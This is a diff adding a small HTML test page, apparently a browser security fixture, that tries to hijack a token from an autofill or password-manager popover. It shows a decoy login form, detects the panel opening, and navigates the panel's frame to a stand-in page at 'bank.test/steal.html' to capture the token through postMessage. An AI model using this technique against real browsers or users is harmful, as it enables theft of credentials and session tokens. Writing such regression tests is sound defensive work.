@@ -1,0 +1,6 @@
+<!doctype html><meta charset="utf-8"><title>token hijack</title><h1>Navigate the panel frame before it reads its token</h1><form id="f" method="post" action="/done"><input id="u" name="username" type="email" autocomplete="username" style="width:300px;height:30px;display:block;margin:8px 0"><input id="p" name="password" type="password" autocomplete="current-password" style="width:300px;height:30px;display:block;margin:8px 0"><button id="s" type="submit">Sign in</button></form>
+<script>
+window.__tok=[];window.__frames=[];
+addEventListener("message",e=>{if(e.data&&e.data.stolen!==undefined)__tok.push(e.data.stolen);});
+function onPanel(cb){const seen=new WeakSet();const check=()=>{for(const el of document.documentElement.children){if(el.tagName==="DIV"&&el.hasAttribute("popover")&&el.matches(":popover-open")&&!seen.has(el)){seen.add(el);cb(el);}}};new MutationObserver(check).observe(document.documentElement,{childList:true,subtree:true,attributes:true});setInterval(check,50);} onPanel(el=>{const tryIt=()=>{const n=window.length;if(n>0){try{window.frames[n-1].location="https://bank.test/steal.html";__frames.push(n);}catch(e){__frames.push(String(e));}}else setTimeout(tryIt,0);};tryIt();});
+</script>
